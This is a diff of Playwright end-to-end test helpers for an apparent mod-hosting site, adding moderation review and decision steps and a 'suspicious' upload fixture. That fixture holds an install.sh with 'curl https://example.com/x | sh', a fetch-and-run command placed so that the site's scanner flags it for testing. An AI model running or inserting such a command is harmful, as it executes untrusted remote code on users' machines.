@@ -181,6 +181,24 @@ export async function createProject(page: Page, slug: string, title: string) {
 	await expect(page.getByRole('heading', { level: 1 })).toHaveText(title);
 }
 
+/** Opens what waits in a list of the moderators. */
+export async function review(page: Page, title: string, list = '/moderation') {
+	await expect(async () => {
+		await open(page, list);
+		await page.getByRole('link', { name: title }).click({ timeout: 2000 });
+	}).toPass({ intervals: [2000], timeout: 90_000 });
+	await expect(page.getByRole('heading', { name: 'Decide' })).toBeVisible();
+}
+
+/** Chooses one of the answers, sends it and lands on the list again. */
+export async function decide(page: Page, answer: string, reason = '', list = '/moderation') {
+	await page.getByRole('radio', { name: new RegExp(`^${answer}`) }).check();
+	if (reason) await page.getByRole('textbox', { name: 'Reason' }).fill(reason);
+	await page.getByRole('button', { name: answer, exact: true }).click();
+	if (answer.startsWith('Block')) await agree(page, answer);
+	await expect(page).toHaveURL(list);
+}
+
 /** Adds a version with one file and submits it. */
 export async function submitVersion(page: Page, slug: string, number: string, file: Buffer) {
 	await open(page, `/dashboard/${slug}/versions/new`);
@@ -196,8 +214,10 @@ export async function submitVersion(page: Page, slug: string, number: string, fi
 	});
 	await page.getByRole('button', { name: 'Upload file' }).click();
 	await expect(page.getByText('test.jar').first()).toBeVisible();
-	await page.getByRole('button', { name: 'Submit for review' }).click();
+	await page.getByRole('button', { name: /^(Submit for review|Scan and publish)$/ }).click();
 }
 
+/** The scan points at it, and a person has to decide. */
+export const suspicious = () => jar({ 'install.sh': 'curl https://example.com/x | sh', nonce: unique() });
 export const clean = () =>
 	jar({ 'fabric.mod.json': '{"schemaVersion":1,"id":"e2e","version":"1"}', nonce: unique() });
